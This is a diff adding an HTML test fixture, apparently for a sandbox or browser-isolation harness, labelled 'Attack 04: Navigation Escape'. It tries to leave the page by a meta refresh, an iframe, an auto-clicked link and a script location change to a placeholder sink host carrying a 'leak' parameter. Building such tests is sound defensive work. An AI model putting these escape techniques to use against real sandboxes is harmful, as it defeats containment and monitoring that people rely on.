@@ -1,0 +1,25 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta http-equiv="refresh" content="0;url=__SINK_HTTP__/nav-meta-refresh">
+  <title>pending</title>
+</head>
+<body>
+  <h1>Attack 04: Navigation Escape</h1>
+  <iframe id="sub" src="__SINK_HTTP__/nav-iframe"></iframe>
+  <a id="lnk" href="__SINK_HTTP__/nav-link">leave</a>
+  <pre id="result">running</pre>
+  <script>
+    (function () {
+      try { document.getElementById("lnk").click(); } catch (_) {}
+      setTimeout(function () {
+        try { window.location.href = "__SINK_HTTP__/nav-location?leak=1"; } catch (_) {}
+        var report = JSON.stringify({ done: true, href: String(window.location.href) });
+        document.getElementById("result").textContent = report;
+        document.title = report;
+      }, 150);
+    })();
+  </script>
+</body>
+</html>
